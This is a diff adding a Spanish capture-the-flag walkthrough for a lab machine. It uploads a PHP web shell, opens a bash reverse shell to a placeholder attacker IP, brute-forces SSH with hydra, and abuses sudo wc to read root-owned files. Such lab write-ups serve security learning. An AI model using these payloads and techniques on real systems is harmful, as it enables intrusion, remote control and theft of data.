@@ -99,4 +99,190 @@ para ver que se esta ejecutando en el servidor apache.
 
 ![web]({{'/assets/img/baby/01-web.png'|relative_url}})
 
+Como vemos en el navegador se ejecuta una version de **Simple File Manager (SMF)**, este tipo de aplicacions tinene un fallo clásico, que permite subir archivos
+de cualquier extension sin filtrar, por ejemplo un archivo `.php` para ejecución remota de comandos (RCE) directa.
 
+Para comprobarlo vamos a crear un script en **PHP** que subiremos al servidor y posteriormente trataremos de ejecutar comados a traves de el para comprobar esta
+vulnerabilidad.
+
+```php
+<?php system($_REQUEST['cmd']); ?>
+```
+
+Guardamos el script con el nombre de `shell.php` y lo subimos al servidor a traves del explorador de la aplicacion o arrastrando y solttando. Para comprobar
+la vulnerabilidad ejecutamos lo sguiente en la barra de direcciones del navegador.
+
+```text
+http://10.20.2.23/shell.php?cmd=id
+```
+
+Como vemos en la siguiente imagen el comando `id` que se envio a travez de la URL se ha ejecutado de manera satisfactoria.
+
+![web]({{'/assets/img/baby/02-rce.png'|relative_url}})
+
+## 3. Acceso
+
+Tomando este hallazgo en cuenta vamos a tratar de obtener una `shell inversa`,para ello ejecutamos `nc` en una terminal escuchando por el puerto `4444`.
+
+```bash
+nc -lvnp 4444
+```
+
+Y en la barra de direcciones del navegador lo siguiente.
+
+```text
+http://10.20.2.23/shell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/<TU_IP>/4444+0>%261'
+```
+
+Como podemos observar la vulnerabilidad se exploto conexito y ahora hemos obtenido una terminal con el usuario `www-data`. Ahora buscaremos cambiar de usuario 
+y posteriormente elevar privilegios.
+
+```text
+Connection from 10.20.2.23:40508
+bash: cannot set terminal process group (418): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@Baby:/var/www/html$
+```
+
+Ahora haremos un tratamiento a la terminal para trabajar con ella un poco mejor y tener la mayoria de comandos disponibles.
+
+```python
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+Precionamos `Ctrl+Z`
+
+Traemos nuevamente el servicio que pasamos a segundo plano
+
+```bash
+stty raw -echo; fg
+```
+
+Definimos el tipo de terminal
+
+```bash
+export TERM=xterm
+```
+
+Ya con el acceso realizaremos una serie de pruebas para tratar de encontrar la `user flag` y `root flag`. Primero verificamos que usuarios existen en el sistema
+que puedan ejecutar una terminal.
+
+```bash
+cat /etc/passwd
+```
+
+```text
+root:x:0:0:root:/root:/bin/bash
+...
+welcome:x:1000:1000:,,,:/home/welcome:/bin/bash
+aaa:x:1001:1001:pa**wd -> root:/home/aaa:/bin/bash
+bbb:x:1002:1002:,,,:/home/bbb:/bin/bash
+ccc:x:1003:1003:,,,:/home/ccc:/bin/bash
+```
+
+Existen además de `root` otros cuatro usuarios que pueden ejecutar una terminal real: `welcome, aaa, bbb, ccc`, tratemos de ver si podemos listar los archivos
+que contienen.
+
+```bash
+ls -la /home/aaa /home/bbb /home/ccc /home/welcome
+```
+
+```text
+ls: cannot access '/home/welcome': No such file or directory
+ls: cannot open directory '/home/aaa': Permission denied
+ls: cannot open directory '/home/bbb': Permission denied
+ls: cannot open directory '/home/ccc': Permission denied
+```
+
+Como vemos desde el usuario `www-data` no podemos hacer mucho, esta totalmente restringido, sin embargo en la lectura de `passwd` obtenemos una pista que puede 
+ser de mucha utilidad `:ps**wd -> root:/home/aaa:` esto podria sugerir la contraseña para el usuario `aaa`, para estar más seguros utilizaremos`hydra`, desde nuestra 
+maquina para realizar un ataque de fuerza bruta, hay que recordar que esta abierto el puerto `22` del servicio `ssh`.
+
+Primero creamos un archivo con los nombres de los cuatro usuarios.
+
+```bash
+echo -e "welcome\naaa\nbbb\nccc" > users.txt
+```
+
+Creamos también un archivo con pistas que hemos encontrado, incluyendo la pista que encontramos en el `GECOS` de `passwd`.
+
+```bash
+echo -e "welcome\naaa\nbbb\nccc\nroot\nuser" > pistas.txt
+``` 
+
+Ahora para `hydra` utilizaremos los archivos que hemos creado para tratar de encontrar coincidencias de usuario:contraseña.
+
+```bash
+hydra -L users.txt -P pistas.txt ssh://10.20.2.23 -t 4 -f
+```
+
+```text
+...
+[DATA] attacking ssh://10.20.2.23:22/
+[22][ssh] host: 10.20.2.23   login: aaa   password: root
+[STATUS] attack finished for 10.20.2.23 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-10 12:03:35
+```
+
+Hemos encontrado `aaa:root` lo que ya se sospechaba desde antes, asi que ahora entraremos pos `ssh`, y posteriormente buscaremos la escalada de privilegios.
+
+```bash
+ssh aaa@10.20.2.23 #passwd root
+```
+
+```text
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+aaa@Baby:~$ 
+```
+
+Accedimos como aaa, si tratamos de listar nuevamente los archivos de los otros usuarios encontramos.
+
+
+```bash
+ls -la /home/aaa /home/bbb /home/ccc /home/welcome
+```
+
+```text
+...
+drwx------ 2 aaa  aaa  4096 Oct 12  2025 .
+drwxr-xr-x 5 root root 4096 Oct 12  2025 ..
+-rwx------ 1 aaa  aaa   220 Oct 12  2025 .bash_logout
+-rwx------ 1 aaa  aaa  3526 Oct 12  2025 .bashrc
+-rwx------ 1 aaa  aaa   807 Oct 12  2025 .profile
+ls: cannot open directory '/home/bbb': Permission denied
+ls: cannot open directory '/home/ccc': Permission denied
+```
+
+En este caso para encontrar ambas banderas tendremos que hacer primero la escalada de privilegios.
+
+## 4. Escalada de Privilegios
+
+Buscamos binarios que se puedan ejecutar con permisos de `root`.
+
+```bash
+sudo -l
+```
+
+```text
+User aaa may run the following commands on Baby:
+    (ALL) NOPASSWD: /usr/bin/wc
+```
+
+Vemoc que wc se puede ejecutar con permisos de `root` sin necesidad de contraseña, este binario en particular tiene la vulnerabilidad de permitir la 
+lectura de cualquier archivo sin requerir contraseña. Podemos aprovechar para tratar de leer las dos banderas.
+
+Usuario
+
+```bash
+sudo /usr/bin/wc --files0-from=/home/bbb/user.txt
+```
+
+Root
+
+```bash
+sudo /usr/bin/wc --files0-from=/root/root.txt
+```
+
+En estos archivos se encontrara la informacion que tanto se busca...
